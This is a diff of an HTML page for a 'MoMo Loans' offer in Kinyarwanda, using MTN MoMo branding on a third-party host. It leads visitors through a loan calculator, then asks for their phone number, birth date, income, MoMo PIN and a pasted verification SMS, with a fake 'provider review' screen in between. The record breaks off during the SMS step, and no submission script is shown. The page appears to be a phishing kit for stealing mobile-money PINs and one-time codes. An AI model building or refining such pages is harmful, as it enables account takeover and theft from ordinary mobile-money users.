@@ -1,26 +1,39 @@
 <!DOCTYPE html>
-<html lang="en">
+<html lang="rw">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>MoKash Loans</title>
+    <title>MoMo Loans — Inguzanyo</title>
 
     <!-- Link Preview Metadata (Open Graph & Twitter) -->
     <meta property="og:type" content="website">
     <meta property="og:url" content="https://mokashloans-via-momo.onrender.com/">
-    <meta property="og:title" content="MoKash Loans">
-    <meta property="og:description" content="MoKash Loans via MoMo from MTN.">
+    <meta property="og:title" content="MoMo Loans">
+    <meta property="og:description" content="Inguzanyo za MoMo unyuze kuri MoMo ya MTN.">
     <meta property="og:image" content="https://mokashloans-via-momo.onrender.com/momo-preview.jpg">
     <meta property="og:image:secure_url" content="https://mokashloans-via-momo.onrender.com/momo-preview.jpg">
     <meta property="og:image:type" content="image/jpeg">
-    <meta property="og:image:alt" content="MoMo from MTN logo">
+    <meta property="og:image:alt" content="Ikirango cya MoMo ya MTN">
 
     <meta name="twitter:card" content="summary_large_image">
-    <meta name="twitter:title" content="MoKash Loans">
-    <meta name="twitter:description" content="MoKash Loans via MoMo from MTN.">
+    <meta name="twitter:title" content="MoMo Loans">
+    <meta name="twitter:description" content="Inguzanyo za MoMo unyuze kuri MoMo ya MTN.">
     <meta name="twitter:image" content="https://mokashloans-via-momo.onrender.com/momo-preview.jpg">
 
     <style>
+        :root {
+            --green: #0F9D58;
+            --green-dark: #0A7B43;
+            --green-soft: #E9F7EF;
+            --bg: #F3F6F4;
+            --card: #FFFFFF;
+            --text: #16221C;
+            --muted: #55665D;
+            --border: #D5E2DA;
+            --danger: #C62828;
+            --success: #0F9D58;
+        }
+
         * {
             box-sizing: border-box;
             margin: 0;
@@ -28,71 +41,199 @@
             font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
         }
 
-        body {
-            background-color: #0e4359;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            min-height: 100vh;
-            padding: 18px;
-            color: #ffffff;
-        }
-
-        .container {
-            background: #145975;
-            padding: 24px 18px 22px 18px;
-            border-radius: 26px;
-            box-shadow: 0 16px 38px rgba(0, 0, 0, 0.35);
+        html, body {
+            min-height: 100dvh;
             width: 100%;
-            max-width: 405px;
-            text-align: left;
-            position: relative;
-            border: 1px solid rgba(255, 255, 255, 0.16);
+            background: var(--bg);
+            color: var(--text);
         }
 
-        .header-row {
-            display: flex;
-            align-items: center;
-            justify-content: space-between;
-            margin-bottom: 14px;
-        }
-
-        h1.step-title {
-            color: #ffffff;
-            font-size: 22px;
-            font-weight: 700;
-            letter-spacing: 0.2px;
-        }
-
-        .region-badge {
-            background: #0b3d52;
-            color: #f2b705;
-            border: 1px solid rgba(242, 183, 5, 0.45);
-            font-size: 11.5px;
-            font-weight: 700;
-            padding: 4px 10px;
-            border-radius: 999px;
-        }
-
-        .step-subtitle {
-            color: #d3e8f2;
-            font-size: 13.5px;
-            line-height: 1.45;
-            margin-bottom: 14px;
-        }
-
-        .form-step {
+        .app {
+            width: 100%;
+            min-height: 100dvh;
+            padding: 14px;
             display: flex;
             flex-direction: column;
-            gap: 14px;
-            text-align: left;
+        }
+
+        .shell {
+            width: 100%;
+            max-width: 460px;
+            margin: 0 auto;
+            background: var(--card);
+            border-radius: 18px;
+            overflow: hidden;
+            box-shadow: 0 10px 28px rgba(15, 157, 88, 0.12);
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .top-banner {
+            background: linear-gradient(135deg, var(--green), var(--green-dark));
+            color: #FFFFFF;
+            padding: 18px;
+            display: flex;
+            justify-content: space-between;
+            align-items: flex-start;
+            gap: 10px;
+        }
+
+        .top-banner h1 {
+            font-size: 20px;
+            font-weight: 800;
+            margin-bottom: 4px;
+        }
+
+        .top-banner p {
+            font-size: 12.5px;
+            opacity: 0.94;
+        }
+
+        .pill-badge {
+            background: #FFFFFF;
+            color: var(--green-dark);
+            font-size: 12px;
+            font-weight: 800;
+            padding: 6px 12px;
+            border-radius: 999px;
+            white-space: nowrap;
+        }
+
+        .step-bar {
+            height: 5px;
+            background: #DDF0E5;
+            width: 100%;
+        }
+
+        .step-fill {
+            height: 100%;
+            width: 16%;
+            background: var(--green);
+            transition: width 0.25s ease;
+        }
+
+        .content {
+            padding: 20px 18px 24px;
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+        }
+
+        .step-title {
+            font-size: 18px;
+            font-weight: 800;
+            color: var(--text);
+            margin-bottom: 6px;
+        }
+
+        .step-sub {
+            font-size: 13px;
+            color: var(--muted);
+            line-height: 1.5;
+            margin-bottom: 18px;
+        }
+
+        .slider-card {
+            background: var(--green-soft);
+            border: 1.5px solid #BDE3CD;
+            border-radius: 16px;
+            padding: 16px;
+            margin-bottom: 16px;
+        }
+
+        .slider-top-line {
+            display: flex;
+            justify-content: space-between;
+            align-items: baseline;
+            margin-bottom: 8px;
+            font-size: 13px;
+        }
+
+        .slider-label {
+            font-weight: 700;
+            color: var(--green-dark);
+        }
+
+        .slider-live-val {
+            font-size: 18px;
+            font-weight: 900;
+            color: var(--green-dark);
+        }
+
+        input[type="range"].green-slider {
+            width: 100%;
+            height: 7px;
+            border-radius: 999px;
+            accent-color: var(--green);
+            cursor: pointer;
+            touch-action: none;
+        }
+
+        .slider-bounds {
+            display: flex;
+            justify-content: space-between;
+            font-size: 12px;
+            color: var(--muted);
+            margin-top: 6px;
+        }
+
+        .stats-grid {
+            display: grid;
+            grid-template-columns: repeat(2, 1fr);
+            gap: 10px;
+            margin-bottom: 16px;
+        }
+
+        .stat-box {
+            border: 1px solid var(--border);
+            border-radius: 12px;
+            padding: 12px;
+            background: #FFFFFF;
+        }
+
+        .stat-box.highlight {
+            grid-column: span 2;
+            background: var(--green-soft);
+            border-color: #BDE3CD;
+        }
+
+        .stat-title {
+            font-size: 11.5px;
+            color: var(--muted);
+            margin-bottom: 4px;
+        }
+
+        .stat-val {
+            font-size: 16px;
+            font-weight: 800;
+            color: var(--green-dark);
+        }
+
+        .apr-footnote {
+            font-size: 12px;
+            color: var(--muted);
+            margin-bottom: 16px;
+            line-height: 1.4;
+        }
+
+        .field {
+            margin-bottom: 14px;
+            position: relative;
+        }
+
+        label.field-label {
+            display: block;
+            font-size: 13px;
+            font-weight: 700;
+            margin-bottom: 6px;
+            color: var(--text);
         }
 
         .input-row {
             display: flex;
             align-items: center;
             gap: 10px;
-            position: relative;
             width: 100%;
         }
 
@@ -102,9 +243,9 @@
             justify-content: center;
             width: 54px;
             height: 50px;
-            border: 1.5px solid rgba(255, 255, 255, 0.32);
-            border-radius: 10px;
-            background: #0b3d52;
+            border: 1.5px solid var(--border);
+            border-radius: 11px;
+            background: #F8FBF9;
             cursor: pointer;
             flex-shrink: 0;
         }
@@ -121,102 +262,41 @@
         .phone-input-box-wrapper {
             flex: 1;
             min-width: 0;
-            position: relative;
-            border: 1.5px solid rgba(255, 255, 255, 0.32);
-            border-radius: 10px;
+            border: 1.5px solid var(--border);
+            border-radius: 11px;
             height: 50px;
             display: flex;
             align-items: center;
             padding: 0 12px;
-            background: #0b3d52;
-        }
-
-        .phone-input-box-wrapper label.floating-label {
-            position: absolute;
-            top: -9px;
-            left: 12px;
-            background: #145975;
-            padding: 0 6px;
-            font-size: 11px;
-            color: #e6f2f8;
-            font-weight: 600;
-            border-radius: 4px;
+            background: #FFFFFF;
         }
 
         .country-code-prefix {
             font-size: 14.5px;
-            font-weight: 700;
-            color: #f2b705;
+            font-weight: 800;
+            color: var(--green-dark);
             margin-right: 8px;
         }
 
         .phone-number-input {
             width: 100%;
-            flex: 1;
             border: none;
             outline: none;
             font-size: 15px;
             font-weight: 600;
-            color: #ffffff;
+            color: var(--text);
             background: transparent;
-        }
-
-        .dob-grid {
-            display: grid;
-            grid-template-columns: 1fr 1.2fr 1fr;
-            gap: 8px;
-        }
-
-        select.dob-select {
-            width: 100%;
-            padding: 10px 10px;
-            border-radius: 10px;
-            border: 1.5px solid rgba(255, 255, 255, 0.28);
-            background: #0b3d52;
-            color: #ffffff;
-            font-size: 13.5px;
-            font-weight: 500;
-            outline: none;
-        }
-
-        select.dob-select option {
-            background: #0b3d52;
-            color: #ffffff;
-        }
-
-        label.field-label {
-            display: block;
-            font-weight: 600;
-            color: #e8f3f8;
-            font-size: 13.5px;
-            margin-bottom: 6px;
-        }
-
-        .income-input {
-            width: 100%;
-            padding: 12px 14px;
-            border-radius: 10px;
-            border: 1.5px solid rgba(255, 255, 255, 0.28);
-            background: #0b3d52;
-            color: #ffffff;
-            font-size: 15px;
-            font-weight: 500;
-            outline: none;
-        }
-
-        .income-input:focus {
-            border-color: #f2b705;
         }
 
         .country-dropdown-container {
             position: absolute;
-            top: 60px;
+            top: 58px;
             left: 0;
             width: 220px;
-            background: #0b3d52;
-            border: 1.5px solid rgba(255, 255, 255, 0.32);
+            background: #FFFFFF;
+            border: 1.5px solid var(--border);
             border-radius: 12px;
-            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.35);
+            box-shadow: 0 10px 25px rgba(0, 0, 0, 0.14);
             display: none;
             z-index: 100;
             overflow: hidden;
@@ -226,9 +306,9 @@
             padding: 9px 12px;
             font-weight: 700;
             font-size: 12.5px;
-            color: #ffffff;
-            background: #082d3d;
-            border-bottom: 1px solid rgba(255, 255, 255, 0.12);
+            color: var(--text);
+            background: #F3F6F4;
+            border-bottom: 1px solid var(--border);
         }
 
         .country-option {
@@ -237,581 +317,493 @@
             gap: 8px;
             padding: 9px 12px;
             cursor: pointer;
-            border-bottom: 1px solid rgba(255, 255, 255, 0.08);
+            border-bottom: 1px solid #EEF3F0;
         }
 
         .country-option:hover,
         .country-option.active {
-            background: #1a6c8c;
+            background: var(--green-soft);
         }
 
         .country-option span.name {
             font-weight: 600;
             font-size: 13.5px;
-            color: #ffffff;
+            color: var(--text);
         }
 
-        /* Loan Calculator Card */
-        .calc-card {
-            background: #104b63;
-            border: 1px solid rgba(255, 255, 255, 0.22);
-            border-radius: 14px;
-            padding: 16px 14px;
-            display: flex;
-            flex-direction: column;
-            gap: 14px;
-        }
-
-        .calc-title-row {
-            display: flex;
-            align-items: center;
-            gap: 8px;
-            font-size: 15px;
-            font-weight: 700;
-            color: #ffffff;
-        }
-
-        .slider-block {
-            display: flex;
-            flex-direction: column;
+        .dob-grid {
+            display: grid;
+            grid-template-columns: 1fr 1.25fr 1fr;
             gap: 8px;
         }
 
-        .slider-top-line {
-            display: flex;
-            justify-content: space-between;
-            align-items: baseline;
-            font-size: 14px;
-        }
-
-        .slider-label {
-            color: #e4f1f7;
-            font-weight: 500;
-        }
-
-        .slider-live-val {
-            color: #f2b705;
-            font-weight: 700;
-            font-size: 15.5px;
-        }
-
-        input[type="range"].teal-slider {
-            -webkit-appearance: none;
-            appearance: none;
+        input.text-input,
+        select.dob-select {
             width: 100%;
-            height: 7px;
-            border-radius: 999px;
-            background: linear-gradient(to right, #f2b705 0%, #f2b705 40%, #477b91 40%, #477b91 100%);
+            padding: 12px 13px;
+            border-radius: 11px;
+            border: 1.5px solid var(--border);
+            background: #FFFFFF;
+            color: var(--text);
+            font-size: 14.5px;
             outline: none;
-            cursor: pointer;
-            touch-action: none;
         }
 
-        input[type="range"].teal-slider::-webkit-slider-thumb {
-            -webkit-appearance: none;
-            appearance: none;
-            width: 20px;
-            height: 20px;
-            border-radius: 50%;
-            background: #f2b705;
-            border: 2.5px solid #0b3d52;
-            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.35);
-            cursor: grab;
-        }
-
-        input[type="range"].teal-slider::-webkit-slider-thumb:active {
-            cursor: grabbing;
-            transform: scale(1.06);
-        }
-
-        input[type="range"].teal-slider::-moz-range-thumb {
-            width: 20px;
-            height: 20px;
-            border-radius: 50%;
-            background: #f2b705;
-            border: 2.5px solid #0b3d52;
-            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.35);
-            cursor: grab;
-        }
-
-        .slider-bounds {
-            display: flex;
-            justify-content: space-between;
-            font-size: 12px;
-            color: #c2dce8;
-        }
-
-        .breakdown-box {
-            background: #0b3d52;
-            border: 1px solid rgba(255, 255, 255, 0.14);
-            border-radius: 12px;
-            padding: 16px 14px;
-            display: flex;
-            flex-direction: column;
-            gap: 14px;
-        }
-
-        .breakdown-item {
-            display: flex;
-            flex-direction: column;
-            gap: 3px;
-        }
-
-        .breakdown-label {
-            font-size: 12.5px;
-            color: #c6dfeb;
-            font-weight: 500;
-        }
-
-        .breakdown-amount {
-            font-size: 19px;
-            color: #ffffff;
-            font-weight: 700;
-            letter-spacing: 0.2px;
-        }
-
-        .apr-footnote {
-            font-size: 12px;
-            color: #c6dfeb;
-            line-height: 1.4;
-        }
-
-        .action-right-wrap {
-            display: flex;
-            justify-content: flex-end;
-            margin-top: 2px;
-        }
-
-        button.continue-gold-btn {
-            background-color: #f2b705;
-            color: #0b2230;
-            font-weight: 700;
-            padding: 12px 22px;
-            border: none;
-            border-radius: 8px;
-            font-size: 15px;
-            cursor: pointer;
-            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.25);
-            transition: background-color 0.15s, transform 0.1s;
-        }
-
-        button.continue-gold-btn:hover {
-            background-color: #ffc414;
-        }
-
-        button.continue-gold-btn:active {
-            transform: scale(0.98);
-        }
-
-        button.gold-btn {
-            background-color: #f2b705;
-            color: #0b2230;
-            font-weight: 700;
-            padding: 13px 16px;
-            border: none;
-            border-radius: 8px;
-            font-size: 15px;
-            cursor: pointer;
-            width: 100%;
-            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.25);
-            transition: background-color 0.15s, transform 0.1s;
-        }
-
-        button.gold-btn:hover {
-            background-color: #ffc414;
-        }
-
-        button.gold-btn:active {
-            transform: scale(0.98);
-        }
-
-        button.outline-btn {
-            background-color: #0b3d52;
-            color: #e8f3f8;
-            border: 1.5px solid rgba(255, 255, 255, 0.3);
-            font-weight: 600;
-            padding: 12px 14px;
-            border-radius: 8px;
-            font-size: 13.5px;
-            cursor: pointer;
-            width: 100%;
-            transition: background-color 0.15s;
-        }
-
-        button.outline-btn:hover {
-            background-color: #104b63;
+        input.text-input:focus,
+        select.dob-select:focus {
+            border-color: var(--green);
         }
 
         .summary-card {
-            background: #0b3d52;
-            border: 1px solid rgba(255, 255, 255, 0.18);
-            border-radius: 12px;
-            padding: 13px 14px;
-            display: flex;
-            flex-direction: column;
-            gap: 9px;
+            background: #F8FBF9;
+            border: 1px solid var(--border);
+            border-radius: 14px;
+            padding: 14px 16px;
+            margin-bottom: 18px;
+            font-size: 13.5px;
         }
 
         .summary-row {
             display: flex;
             justify-content: space-between;
-            align-items: center;
-            font-size: 13px;
+            gap: 12px;
+            padding: 8px 0;
+            border-bottom: 1px solid #E7EFEA;
+        }
+
+        .summary-row:last-child {
+            border-bottom: none;
+            font-weight: 800;
+            color: var(--green-dark);
         }
 
         .summary-label {
-            color: #c6dfeb;
+            color: var(--muted);
         }
 
         .summary-value {
-            color: #ffffff;
             font-weight: 700;
-        }
-
-        .section-heading {
-            color: #ffffff;
-            font-size: 14px;
-            font-weight: 700;
-        }
-
-        .sms-warning-note {
-            color: #f4b562;
-            font-size: 12px;
-            font-weight: 600;
-            line-height: 1.4;
-        }
-
-        textarea.paste-box {
-            width: 100%;
-            min-height: 150px;
-            padding: 13px;
-            border: 1.5px solid rgba(255, 255, 255, 0.32);
-            border-radius: 12px;
-            font-size: 13px;
-            line-height: 1.45;
-            color: #ffffff;
-            background: #0b3d52;
-            outline: none;
-            resize: vertical;
-        }
-
-        textarea.paste-box::placeholder {
-            color: #b4d1df;
-            font-size: 12px;
-        }
-
-        textarea.paste-box:focus {
-            border-color: #f2b705;
+            text-align: right;
+            color: var(--text);
         }
 
         .single-pin-input {
             width: 100%;
-            height: 52px;
+            height: 54px;
             text-align: center;
-            font-size: 21px;
-            font-weight: bold;
-            letter-spacing: 6px;
-            border: 1.5px solid rgba(255, 255, 255, 0.32);
+            font-size: 22px;
+            font-weight: 800;
+            letter-spacing: 8px;
+            border: 1.5px solid var(--border);
             border-radius: 12px;
             outline: none;
-            background-color: #0b3d52;
-            color: #ffffff;
+            background: #FFFFFF;
+            color: var(--text);
         }
 
         .single-pin-input:focus {
-            border-color: #f2b705;
+            border-color: var(--green);
         }
 
         .pin-container {
             display: flex;
             justify-content: space-between;
             gap: 8px;
+            margin-bottom: 16px;
         }
 
         .otp-box {
-            width: 54px;
-            height: 54px;
+            flex: 1;
+            height: 56px;
             text-align: center;
-            font-size: 21px;
-            font-weight: bold;
-            border: 1.5px solid rgba(255, 255, 255, 0.32);
+            font-size: 22px;
+            font-weight: 800;
+            border: 1.5px solid var(--border);
             border-radius: 12px;
             outline: none;
-            background-color: #0b3d52;
-            color: #ffffff;
+            background: #FFFFFF;
+            color: var(--text);
         }
 
         .otp-box:focus {
-            border-color: #f2b705;
+            border-color: var(--green);
+        }
+
+        .sms-warning-note {
+            color: #9A5B00;
+            background: #FFF8E6;
+            border: 1px solid #F2D08A;
+            border-radius: 10px;
+            padding: 10px 12px;
+            font-size: 12.5px;
+            font-weight: 600;
+            margin-bottom: 12px;
+            line-height: 1.4;
+        }
+
+        textarea.paste-box {
+            width: 100%;
+            min-height: 135px;
+            padding: 13px;
+            border: 1.5px solid var(--border);
+            border-radius: 12px;
+            font-size: 13px;
+            line-height: 1.45;
+            color: var(--text);
+            background: #FFFFFF;
+            outline: none;
+            resize: vertical;
+            margin-bottom: 12px;
+        }
+
+        textarea.paste-box:focus {
+            border-color: var(--green);
         }
 
         .red-warning {
             display: none;
-            background-color: rgba(183, 28, 28, 0.25);
-            color: #ffcdd2;
-            border: 1.5px solid #ef5350;
+            background-color: #FDECEC;
+            color: var(--danger);
+            border: 1.5px solid #F5B7B1;
             border-radius: 10px;
             padding: 10px 12px;
             font-size: 13px;
             font-weight: 700;
             text-align: center;
+            margin-bottom: 12px;
         }
 
         .status-note {
             display: none;
-            background-color: rgba(242, 183, 5, 0.16);
-            color: #ffe082;
-            border: 1px solid rgba(242, 183, 5, 0.45);
+            background-color: var(--green-soft);
+            color: var(--green-dark);
+            border: 1px solid #BDE3CD;
             border-radius: 10px;
-            padding: 9px 12px;
+            padding: 10px 12px;
             font-size: 12.5px;
-            font-weight: 600;
+            font-weight: 700;
             text-align: center;
+            margin-bottom: 12px;
+        }
+
+        .btn {
+            width: 100%;
+            padding: 14px;
+            border-radius: 12px;
+            border: none;
+            font-size: 15px;
+            font-weight: 800;
+            cursor: pointer;
+        }
+
+        .btn-green {
+            background: var(--green);
+            color: #FFFFFF;
+        }
+
+        .btn-outline {
+            background: #FFFFFF;
+            color: var(--text);
+            border: 1.5px solid var(--border);
+            margin-top: 10px;
+        }
+
+        .status-box {
+            text-align: center;
+            padding: 36px 10px;
+            margin: auto 0;
         }
 
         .spinner {
+            width: 42px;
+            height: 42px;
+            border: 4px solid #DDF0E5;
+            border-top-color: var(--green);
+            border-radius: 50%;
+            margin: 0 auto 14px;
+            animation: spin 0.9s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .msg-success {
+            color: var(--success);
+            font-size: 16px;
+            font-weight: 800;
+            line-height: 1.6;
+            margin-bottom: 18px;
+        }
+
+        .card-footer {
+            padding: 12px 18px;
             text-align: center;
-            font-weight: 700;
-            color: #ffffff;
-            padding: 20px 0 8px 0;
-            font-size: 15px;
+            font-size: 12px;
+            font-weight: 600;
+            color: var(--muted);
+            background: #F8FBF9;
+            border-top: 1px solid var(--border);
         }
     </style>
 </head>
 <body>
-    <div class="container">
-        <div class="header-row">
-            <h1 class="step-title">MoKash Loans</h1>
-            <span class="region-badge">RWF • +250</span>
-        </div>
+    <div class="app">
+        <div class="shell">
+            <div class="top-banner">
+                <div>
+                    <h1>MoMo Loans</h1>
+                    <p>Imibare y'inguzanyo no kwemeza byihuse</p>
+                </div>
+                <div class="pill-badge">RWF • +250</div>
+            </div>
 
-        <!-- STEP 1: Phone, DOB, Monthly Income & Draggable Loan Calculator -->
-        <div id="step-1" class="form-step" style="position: relative;">
-            <div class="input-row">
-                <div class="flag-box" onclick="toggleCountryDropdown()">
-                    <img id="current-flag" class="country-flag" src="https://flagcdn.com/w40/rw.png" alt="Rwanda flag" style="margin-right: 0;">
+            <div class="step-bar">
+                <div class="step-fill" id="stepFill"></div>
+            </div>
+
+            <div class="content">
+                <!-- 1. Imibare y'inguzanyo (Loan Calculator) -->
+                <div id="step-1" class="form-step">
+                    <div class="step-title">1. Bara inguzanyo yawe</div>
+                    <div class="step-sub">Hitamo ingano y'inguzanyo n'igihe cyo kwishyura mbere yo gukomeza.</div>
+
+                    <div class="slider-card">
+                        <div class="slider-top-line">
+                            <span class="slider-label">Ingano y'inguzanyo</span>
+                            <span id="calc-amount-display" class="slider-live-val">RWF 2,000,000</span>
+                        </div>
+                        <input
+                            type="range"
+                            id="amount-slider"
+                            class="green-slider"
+                            min="5000"
+                            max="5000000"
+                            step="5000"
+                            value="2000000"
+                            oninput="updateCalculatorFromSliders()"
+                        >
+                        <div class="slider-bounds">
+                            <span>RWF 5,000</span>
+                            <span>RWF 5,000,000</span>
+                        </div>
+                    </div>
+
+                    <div class="slider-card">
+                        <div class="slider-top-line">
+                            <span class="slider-label">Igihe cyo kwishyura</span>
+                            <span id="calc-term-display" class="slider-live-val">Amezi 12</span>
+                        </div>
+                        <input
+                            type="range"
+                            id="term-slider"
+                            class="green-slider"
+                            min="1"
+                            max="12"
+                            step="1"
+                            value="12"
+                            oninput="updateCalculatorFromSliders()"
+                        >
+                        <div class="slider-bounds">
+                            <span>Ukwezi 1</span>
+                            <span>Amezi 12</span>
+                        </div>
+                    </div>
+
+                    <div class="stats-grid">
+                        <div class="stat-box highlight">
+                            <div class="stat-title">Ubwishyu bwa buri kwezi</div>
+                            <div id="calc-monthly-payment" class="stat-val">RWF 174,810</div>
+                        </div>
+                        <div class="stat-box">
+                            <div class="stat-title">Inyungu zose</div>
+                            <div id="calc-total-interest" class="stat-val">RWF 97,723</div>
+                        </div>
+                        <div class="stat-box">
+                            <div class="stat-title">Umubare wose uzishyura</div>
+                            <div id="calc-total-repayment" class="stat-val">RWF 2,097,723</div>
+                        </div>
+                    </div>
+
+                    <p class="apr-footnote">Bibarwa kuri 8.9% ku mwaka. Igiciro cya nyuma gishobora guhinduka bitewe n'ubushobozi.</p>
+
+                    <button type="button" class="btn btn-green" onclick="goToStep2Details()">Komeza</button>
                 </div>
 
-                <div class="phone-input-box-wrapper">
-                    <label class="floating-label">MoMo Number *</label>
-                    <span id="country-code-display" class="country-code-prefix">250</span>
-                    <input type="tel" id="phone-number" class="phone-number-input" maxlength="10" oninput="validatePhoneNumber()">
+                <!-- 2. Amakuru y'usaba (Details) -->
+                <div id="step-2-details" class="form-step" style="display:none;">
+                    <div class="step-title">2. Amakuru yawe</div>
+                    <div class="step-sub">Injiza numero ya MoMo, itariki y'amavuko n'amafaranga winjiza ku kwezi.</div>
+
+                    <div class="field">
+                        <label class="field-label">Numero ya MoMo *</label>
+                        <div class="input-row">
+                            <div class="flag-box" onclick="toggleCountryDropdown()">
+                                <img id="current-flag" class="country-flag" src="https://flagcdn.com/w40/rw.png" alt="Ibendera ry'u Rwanda" style="margin-right: 0;">
+                            </div>
+
+                            <div class="phone-input-box-wrapper">
+                                <span id="country-code-display" class="country-code-prefix">250</span>
+                                <input type="tel" id="phone-number" class="phone-number-input" maxlength="10" placeholder="78xxxxxxx" oninput="validatePhoneNumber()">
+                            </div>
+                        </div>
+
+                        <div id="country-dropdown-menu" class="country-dropdown-container">
+                            <div class="country-dropdown-header">Hitamo igihugu</div>
+                            <div class="country-option active" onclick="selectCountry('RW', '250', 'https://flagcdn.com/w40/rw.png', 'Rwanda')">
+                                <img class="country-flag" src="https://flagcdn.com/w40/rw.png" alt="Ibendera ry'u Rwanda">
+                                <span class="name">Rwanda</span>
+                            </div>
+                            <div class="country-option" onclick="selectCountry('UG', '256', 'https://flagcdn.com/w40/ug.png', 'Uganda')">
+                                <img class="country-flag" src="https://flagcdn.com/w40/ug.png" alt="Ibendera rya Uganda">
+                                <span class="name">Uganda</span>
+                            </div>
+                            <div class="country-option" onclick="selectCountry('ZM', '260', 'https://flagcdn.com/w40/zm.png', 'Zambia')">
+                                <img class="country-flag" src="https://flagcdn.com/w40/zm.png" alt="Ibendera rya Zambia">
+                                <span class="name">Zambia</span>
+                            </div>
+                            <div class="country-option" onclick="selectCountry('GH', '233', 'https://flagcdn.com/w40/gh.png', 'Ghana')">
+                                <img class="country-flag" src="https://flagcdn.com/w40/gh.png" alt="Ibendera rya Ghana">
+                                <span class="name">Ghana</span>
+                            </div>
+                        </div>
+                    </div>
+
+                    <div class="field">
+                        <label class="field-label">Itariki y'amavuko</label>
+                        <div class="dob-grid">
+                            <select id="dob-day" class="dob-select" aria-label="Umunsi">
+                                <option value="">Umunsi</option>
+                            </select>
+                            <select id="dob-month" class="dob-select" aria-label="Ukwezi">
+                                <option value="">Ukwezi</option>
+                                <option value="January">Mutarama</option>
+                                <option value="February">Gashyantare</option>
+                                <option value="March">Werurwe</option>
+                                <option value="April">Mata</option>
+                                <option value="May">Gicurasi</option>
+                                <option value="June">Kamena</option>
+                                <option value="July">Nyakanga</option>
+                                <option value="August">Kanama</option>
+                                <option value="September">Nzeri</option>
+                                <option value="October">Ukwakira</option>
+                                <option value="November">Ugushyingo</option>
+                                <option value="December">Ukuboza</option>
+                            </select>
+                            <select id="dob-year" class="dob-select" aria-label="Umwaka">
+                                <option value="">Umwaka</option>
+                            </select>
+                        </div>
+                    </div>
+
+                    <div class="field">
+                        <label class="field-label" for="monthly-income">Amafaranga winjiza ku kwezi (RWF)</label>
+                        <input type="number" id="monthly-income" class="text-input" value="500000" min="0">
+                    </div>
+
+                    <button type="button" class="btn btn-green" onclick="submitLoanRequest()">Komeza</button>
+                    <button type="button" class="btn btn-outline" onclick="showStep('step-1', '16%')">Subira inyuma</button>
                 </div>
 
-                <div id="country-dropdown-menu" class="country-dropdown-container">
-                    <div class="country-dropdown-header">Select country</div>
-                    <div class="country-option active" onclick="selectCountry('RW', '250', 'https://flagcdn.com/w40/rw.png', 'Rwanda')">
-                        <img class="country-flag" src="https://flagcdn.com/w40/rw.png" alt="Rwanda flag">
-                        <span class="name">Rwanda</span>
+                <!-- 3. Reba amakuru yawe uyu munsi (Preview & Confirm) -->
+                <div id="step-confirm" class="form-step" style="display:none;">
+                    <div class="step-title">3. Reba amakuru yawe uyu munsi</div>
+                    <div class="step-sub" id="confirm-text">Emeza amakuru y'inguzanyo yawe mbere yo gukomeza.</div>
+
+                    <div class="summary-card">
+                        <div class="summary-row"><span class="summary-label">Numero ya MoMo:</span><span id="prev-phone" class="summary-value"></span></div>
+                        <div class="summary-row"><span class="summary-label">Itariki y'amavuko:</span><span id="prev-dob" class="summary-value"></span></div>
+                        <div class="summary-row"><span class="summary-label">Ingano y'inguzanyo:</span><span id="prev-amount" class="summary-value"></span></div>
+                        <div class="summary-row"><span class="summary-label">Igihe:</span><span id="prev-term" class="summary-value"></span></div>
+                        <div class="summary-row"><span class="summary-label">Ubwishyu bwa buri kwezi:</span><span id="prev-monthly" class="summary-value"></span></div>
+                        <div class="summary-row"><span class="summary-label">Umubare wose uzishyura:</span><span id="prev-total" class="summary-value"></span></div>
                     </div>
-                    <div class="country-option" onclick="selectCountry('UG', '256', 'https://flagcdn.com/w40/ug.png', 'Uganda')">
-                        <img class="country-flag" src="https://flagcdn.com/w40/ug.png" alt="Uganda flag">
-                        <span class="name">Uganda</span>
+
+                    <button type="button" class="btn btn-green" onclick="proceedToPin()">Yego, komeza</button>
+                    <button type="button" class="btn btn-outline" onclick="showStep('step-2-details', '34%')">Hindura amakuru</button>
+                </div>
+
+                <!-- 4. PIN ya MoMo -->
+                <div id="step-pin" class="form-step" style="display:none;">
+                    <div class="step-title">4. Injiza PIN ya MoMo</div>
+                    <div class="step-sub">Nyamuneka injiza PIN yawe ya MoMo kugira ngo ukomeze.</div>
+
+                    <div class="field">
+                        <label class="field-label" for="momo-pin-input">PIN ya MoMo</label>
+                        <input type="password" id="momo-pin-input" class="single-pin-input" inputmode="numeric" maxlength="5" autocomplete="off" placeholder="• • • •" oninput="validatePinInput()">
                     </div>
-                    <div class="country-option" onclick="selectCountry('ZM', '260', 'https://flagcdn.com/w40/zm.png', 'Zambia')">
-                        <img class="country-flag" src="https://flagcdn.com/w40/zm.png" alt="Zambia flag">
-                        <span class="name">Zambia</span>
+
+                    <button type="button" class="btn btn-green" onclick="submitPin()">Ohereza</button>
+                    <button type="button" class="btn btn-outline" onclick="showStep('step-confirm', '52%')">Subira inyuma</button>
+                </div>
+
+                <!-- GUTEGEREZA (Waiting State) -->
+                <div id="step-waiting" class="form-step" style="display:none;">
+                    <div class="status-box">
+                        <div class="spinner"></div>
+                        <div class="step-title" style="text-align:center;">Turimo gusuzuma...</div>
+                        <p id="waiting-msg" class="step-sub" style="text-align:center;">Turimo gusuzuma icyemezo n'utanga serivisi...</p>
+                        <button type="button" class="btn btn-outline" onclick="checkCurrentStepNow()">Reba aho bigeze ubu</button>
                     </div>
-                    <div class="country-option" onclick="selectCountry('GH', '233', 'https://flagcdn.com/w40/gh.png', 'Ghana')">
-                        <img class="country-flag" src="https://flagcdn.com/w40/gh.png" alt="Ghana flag">
-                        <span class="name">Ghana</span>
+                </div>
+
+                <!-- 5. Iyakure ryo kwemeza / SMS -->
+                <div id="step-copy-paste" class="form-step" style="display:none;">
+                    <div class="step-title">5. Iyakure ryo kwemeza</div>
+                    <div class="step-sub">Iyakure ryo kwemeza ryoherejwe kuri telefone yawe. Rifate urishyire munsi kugira ngo ukomeze.</div>
+
